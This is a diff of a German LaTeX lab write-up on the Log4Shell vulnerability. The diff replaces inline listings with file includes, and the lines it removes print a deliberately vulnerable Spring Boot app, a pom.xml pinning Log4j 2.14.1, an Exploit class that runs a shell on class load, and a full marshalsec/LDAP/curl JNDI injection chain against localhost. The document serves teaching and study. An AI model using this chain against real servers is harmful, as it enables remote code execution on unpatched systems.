@@ -49,113 +49,52 @@ Im Folgenden wird die technische Durchführung eines Log4Shell-Angriffs anhand e
 
 Die in Listing \ref{lst:vuln-app-real} dargestellte Spring Boot-Anwendung implementiert einen REST-Endpunkt unter \texttt{/log}, der Benutzereingaben über den Query-Parameter \texttt{input} entgegennimmt. Der übergebene Wert wird direkt an den Logger übergeben, wodurch Log4j die Eingabe verarbeitet und dabei potenzielle JNDI-Lookups auswertet.
 
-\begin{lstlisting}[language=Java, caption={Verwundbare Spring Boot-Anwendung}, label={lst:vuln-app-real}, breaklines=true, breakatwhitespace=true]
-package com.lab.log4shell;
+\lstinputlisting[
+    language=Java,
+    caption={Verwundbare Spring Boot-Anwendung},
+    label={lst:vuln-app-real},
+    breaklines=true,
+    breakatwhitespace=true
+]{../listings/vuln_app.tex}
 
-import org.springframework.boot.SpringApplication;
-import org.springframework.boot.autoconfigure.SpringBootApplication;
-import org.springframework.web.bind.annotation.GetMapping;
-import org.springframework.web.bind.annotation.RestController;
-import org.apache.logging.log4j.LogManager;
-import org.apache.logging.log4j.Logger;
-
-@SpringBootApplication
-@RestController
-public class App {
-    private static final Logger logger = LogManager.getLogger(App.class);
-
-    public static void main(String[] args) {
-        SpringApplication.run(App.class, args);
-    }
-
-    @GetMapping("/")
-    public String hello() {
-        return "Hello, Log4Shell lab!";
-    }
-
-    @GetMapping("/log")
-    public String logInput(String input) {
-        logger.info("User input: " + input);
-        return "Logged: " + input;
-    }
-}
-\end{lstlisting}
 
 Die Maven-Konfiguration in Listing \ref{lst:pom-xml} zeigt die bewusste Einbindung von Log4j 2.14.1. Spring Boot verwendet standardmäßig Logback als Logging-Framework, weshalb zunächst \texttt{spring-boot-starter-logging} ausgeschlossen und durch \texttt{spring-boot-starter-log4j2} ersetzt werden muss. Die explizite Deklaration der Log4j-Abhängigkeiten in Version 2.14.1 überschreibt die von Spring Boot verwalteten Versionen.
 
-\begin{lstlisting}[language=XML, caption={Maven-Konfiguration mit verwundbarer Log4j-Version}, label={lst:pom-xml}, breaklines=true, breakatwhitespace=true]
-<dependencies>
-    <dependency>
-        <groupId>org.springframework.boot</groupId>
-        <artifactId>spring-boot-starter-web</artifactId>
-        <exclusions>
-            <exclusion>
-                <groupId>org.springframework.boot</groupId>
-                <artifactId>spring-boot-starter-logging</artifactId>
-            </exclusion>
-        </exclusions>
-    </dependency>
+\lstinputlisting[
+    language=XML,
+    caption={Maven-Konfiguration mit verwundbarer Log4j-Version},
+    label={lst:pom-xml},
+    breaklines=true,
+    breakatwhitespace=true
+]{../listings/pom_xml.tex}
 
-    <dependency>
-        <groupId>org.springframework.boot</groupId>
-        <artifactId>spring-boot-starter-log4j2</artifactId>
-    </dependency>
-
-    <dependency>
-        <groupId>org.apache.logging.log4j</groupId>
-        <artifactId>log4j-core</artifactId>
-        <version>2.14.1</version>
-    </dependency>
-    <dependency>
-        <groupId>org.apache.logging.log4j</groupId>
-        <artifactId>log4j-api</artifactId>
-        <version>2.14.1</version>
-    </dependency>
-</dependencies>
-\end{lstlisting}
 
 \subsubsection{Exploit-Klasse}
 
 Für die Ausführung beliebigen Codes wird eine speziell präparierte Java-Klasse benötigt. Listing \ref{lst:exploit-class-real} zeigt eine minimalistische Implementierung, die einen statischen Initializer-Block verwendet. Er wird beim Laden der Klasse durch die JVM automatisch ausgeführt, noch bevor eine Instanz des Objekts erstellt wird. Das gezeigte Beispiel öffnet ein neues Terminalfenster; in tatsächlichen Angriffsszenarien würden Angreifer in der Regel Reverse Shells, Crypto-Miner oder andere schädliche Programme ausführen.
 
-\begin{lstlisting}[language=Java, caption={Exploit-Klasse mit statischem Initializer}, label={lst:exploit-class-real}, breaklines=true, breakatwhitespace=true]
-public class Exploit {
-    static {
-        try {
-            Runtime.getRuntime().exec(
-                new String[]{"/usr/bin/gnome-terminal", "--", "bash"}
-            );
-        } catch (Exception e) {
-            e.printStackTrace();
-        }
-    }
-}
-\end{lstlisting}
+\lstinputlisting[
+    language=Java,
+    caption={Exploit-Klasse mit statischem Initializer},
+    label={lst:exploit-class-real},
+    breaklines=true,
+    breakatwhitespace=true
+]{../listings/exploit_class.tex}
+
 
 \subsubsection{Angriffsdurchführung}
 
 Die vollständige Exploit-Kette erfordert die parallele Ausführung mehrerer Komponenten, die in separaten Terminal-Sitzungen ausgeführt werden müssen. Die erforderlichen Schritte sind in Listing \ref{lst:exploit-execution} dargestellt.
 
-\begin{lstlisting}[language=bash, caption={Vollständige Exploit-Durchführung}, label={lst:exploit-execution}, breaklines=true, breakatwhitespace=true, basicstyle=\small\ttfamily]
-# Terminal 1: Verwundbare Anwendung starten
-mvn clean package
-java -Dcom.sun.jndi.ldap.object.trustURLCodebase=true \
-     -Dlog4j2.enableJndiLookup=true \
-     -jar target/vulnapp-1.0-SNAPSHOT.jar
+\lstinputlisting[
+    language=bash,
+    caption={Vollständige Exploit-Durchführung},
+    label={lst:exploit-execution},
+    breaklines=true,
+    breakatwhitespace=true,
+    basicstyle=\small\ttfamily
+]{../listings/exploit_execution.tex}
 
-# Terminal 2: HTTP-Server fuer Exploit-Klasse
-javac Exploit.java
-python3 -m http.server 8000
-
-# Terminal 3: LDAP Referral Server (marshalsec)
-java -cp marshalsec/marshalsec-0.0.3-SNAPSHOT-all.jar \
-     marshalsec.jndi.LDAPRefServer \
-     "http://127.0.0.1:8000/#Exploit"
-
-# Terminal 4: Angriff ausfuehren
-curl "http://localhost:8080/log?input=\
-%24%7Bjndi%3Aldap%3A%2F%2F127.0.0.1%3A1389%2Fa%7D"
-\end{lstlisting}
 
 Die Anwendung muss mit einer älteren Java 8 Version (z. B. JDK 8u181 oder früher) ausgeführt werden. Neuere Java-Versionen unterbinden standardmäßig das Nachladen von Remote-Klassen über JNDI-Referenzen, weshalb diese ältere Version für den gezeigten Exploit notwendig ist.
 
